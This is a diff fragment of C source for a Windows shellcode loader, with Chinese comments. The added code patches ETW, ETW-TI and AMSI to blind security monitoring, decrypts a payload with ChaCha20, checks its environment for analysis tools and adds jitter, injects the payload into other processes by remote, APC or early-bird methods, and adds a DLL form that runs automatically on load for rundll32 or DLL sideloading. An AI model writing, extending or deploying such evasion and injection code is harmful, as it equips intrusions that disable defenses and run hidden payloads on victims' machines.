 #ifdef HARDEN_ETW
         patch_etw(g_nt, k32);                    /* E2 */
+#endif
+#ifdef HARDEN_ETWTI
+        patch_etwti(g_nt, k32);                  /* E2b */
+#endif
+#ifdef HARDEN_AMSI
+        patch_amsi(k32);                         /* E2c */
 #endif
 #ifdef HARDEN_INDIRECT
         g_gadget = find_syscall_gadget(g_nt);    /* E3 */
@@ -1264,6 +1801,15 @@ static int loader_main(int argc, char **argv)
         logf_("[5] no xor layer");
     }
 
+#if defined(ENC_CHACHA)
+    {
+        extern void chacha20_apply(BYTE *data, size_t len, const BYTE *key, const BYTE *nonce);
+        chacha20_apply((BYTE *)work, dlen, g_chacha_key, g_chacha_nonce);
+        logf_("[5b] chacha20-decoded in place");
+    }
+#endif
+
+
     /* --- 6. 内存保护 --- */
 #if defined(PROT_RWX)
     const DWORD target_prot = PAGE_EXECUTE_READWRITE;
@@ -1312,7 +1858,7 @@ static int loader_main(int argc, char **argv)
 #endif
 
     /* --- 7. 环境检查 + 抖动 [V3-3] --- */
-    if (!anti_analysis(k32)) fatal("bad environment (strict)");
+    if (!verify_only() && !anti_analysis(k32)) fatal("bad environment (strict)");
     {
         pSleep slp = (pSleep)R(k32, "Sleep");
         DWORD j = 300 + (GetTickCount() % 700);
@@ -1321,6 +1867,20 @@ static int loader_main(int argc, char **argv)
     }
 
     /* --- 8. 执行 --- */
+    verify_trace("ready");
+    if (verify_only()) {
+        logf_("[V] verify-only: marker written, payload not executed");
+        return 0;
+    }
+
+#if defined(INJECT_REMOTE) || defined(INJECT_APC) || defined(INJECT_EARLYBIRD)
+    if (inject_payload(k32, work, dlen)) {
+        logf_("[I] injected, skip local execution");
+        return 0;
+    }
+    logf_("[I] injection failed -> fallback to local");
+#endif
+
     logf_("[8] executing (%s) @ %p ...", mode, work);
     exec_payload(k32, work, mode);
     logf_("[9] payload returned");
@@ -1340,5 +1900,37 @@ int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmd, int nShow)
 int main(int argc, char **argv)
 {
     return loader_main(argc, argv);
+}
+#endif
+
+/* ===================================================================== *
+ *  DLL 形态 (v1.4)                                                      *
+ *  导出 Run()/Load() 供 rundll32 / 侧载调用；DllMain 默认在独立线程     *
+ *  自动执行，设 LDR_DLL_MANUAL=1 可改成只由导出函数触发。               *
+ * ===================================================================== */
+#if defined(LOADER_DLL)
+extern "C" __declspec(dllexport) void Run(void)
+{
+    loader_main(0, NULL);
+}
+extern "C" __declspec(dllexport) void Load(void)
+{
+    loader_main(0, NULL);
+}
+static DWORD WINAPI dll_autorun(LPVOID)
+{
+    loader_main(0, NULL);
+    return 0;
+}
+BOOL WINAPI DllMain(HINSTANCE hInst, DWORD reason, LPVOID reserved)
+{
+    (void)hInst; (void)reserved;
+    if (reason == DLL_PROCESS_ATTACH) {
+        char v[8] = {0};
+        if (!(GetEnvironmentVariableA("LDR_DLL_MANUAL", v, sizeof(v)) && v[0] == '1')) {
+            CreateThread(NULL, 0, dll_autorun, NULL, 0, NULL);
+        }
+    }
+    return TRUE;
 }
 #endif
